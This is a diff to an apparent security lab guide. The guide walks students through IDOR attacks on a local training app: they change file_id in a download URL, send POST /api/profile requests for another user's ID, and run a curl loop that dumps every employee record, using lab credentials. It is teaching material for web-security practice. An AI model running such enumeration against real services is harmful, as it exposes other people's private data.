@@ -65,18 +65,24 @@ Each task follows a natural progression: **manual single exploitation first → 
 
 ---
 
-### Task 1: IDOR via URL Parameter (`GET /drive/download`)
+### Task 1: IDOR in GET Request (`GET /drive/download`)
 
 #### Step 1 — Manual Exploitation in the Browser (Primary Method)
 1. Log in as `hai` / `hai123`.
 2. Navigate to **My Drive** (`/drive`).
 3. Click **View** or **Download** on one of your own documents (for example, `file_id=1`).
    *(Tip: If the download happens automatically and you want to see the URL, press **F12 → Network**, click the download button again, right-click the `/drive/download?file_id=1` request, and select **Open in new tab**).*
-4. In the browser's address bar, change `file_id=1` to **`file_id=3`** and press **Enter**:
+4. Copy the download URL from the browser. If the download starts automatically, copy the request URL from **F12 → Network** as described above.
+5. Paste the copied URL into the browser's URL field. It should look like this:
+   ```text
+   http://127.0.0.1:5000/drive/download?file_id=1
+   ```
+6. In the pasted URL, replace `file_id=1` with `file_id=3`:
    ```text
    http://127.0.0.1:5000/drive/download?file_id=3
    ```
-5. Observe that the server returns another employee's document without checking ownership.
+7. Press **Enter** to open the modified URL.
+8. Observe that the server returns another employee's document without checking ownership.
 
 #### Step 2 — Single Request via CLI (Alternative Method)
 You can also authenticate in your terminal to inspect the raw response and HTTP status code directly.
@@ -128,24 +134,28 @@ done
 
 ---
 
-### Task 2: IDOR via Hidden JSON Parameter (`POST /api/profile`)
+### Task 2: IDOR in POST Request (`POST /api/profile`)
 
-Unlike `/drive/download`, the `/profile` page sends the user ID inside a `POST` JSON body rather than in the URL.
+The Personal Profile page sends `user_id` in the JSON body of a POST request to `/api/profile`. The server must verify that the requested profile belongs to the signed-in user.
 
 #### Step 1 — Single Unauthorized Request
-Use the same authenticated session from Task 1 to request Manager `an`'s profile (`user_id: 2`).
+For this task, sign in as Manager `an` (`an123`, ID 2). Request employee `hai`'s profile (`user_id: 1`) to check whether the server allows access to another user's data.
 
 **Windows PowerShell:**
 ```powershell
-$singleBody = @{user_id = 2} | ConvertTo-Json
+$session = New-Object Microsoft.PowerShell.Commands.WebRequestSession
+Invoke-WebRequest -Uri "http://127.0.0.1:5000/login" -Method POST -Body @{username="an"; password="an123"} -WebSession $session | Out-Null
+$singleBody = @{user_id = 1} | ConvertTo-Json
 Invoke-RestMethod -Uri "http://127.0.0.1:5000/api/profile" -Method POST -Body $singleBody -ContentType "application/json" -WebSession $session
 ```
 
 **Linux / macOS / Git Bash:**
 ```bash
+curl -s -c cookies.txt -d "username=an&password=an123" http://127.0.0.1:5000/login -o /dev/null
+
 curl -s -b cookies.txt -X POST http://127.0.0.1:5000/api/profile \
      -H "Content-Type: application/json" \
-     -d '{"user_id": 2}'
+     -d '{"user_id": 1}'
 echo ""
 ```
 
@@ -170,7 +180,9 @@ Loop through `user_id` `1` to `30` to dump all employee records.
 ```bash
 for i in $(seq 1 30); do
   echo -n "ID $i -> "
-  curl -s -b cookies.txt -X POST http://127.0.0.1:5000/api/profile \
+  curl -s -c cookies.txt -d "username=an&password=an123" http://127.0.0.1:5000/login -o /dev/null
+
+curl -s -b cookies.txt -X POST http://127.0.0.1:5000/api/profile \
        -H "Content-Type: application/json" \
        -d "{\"user_id\": $i}"
   echo ""
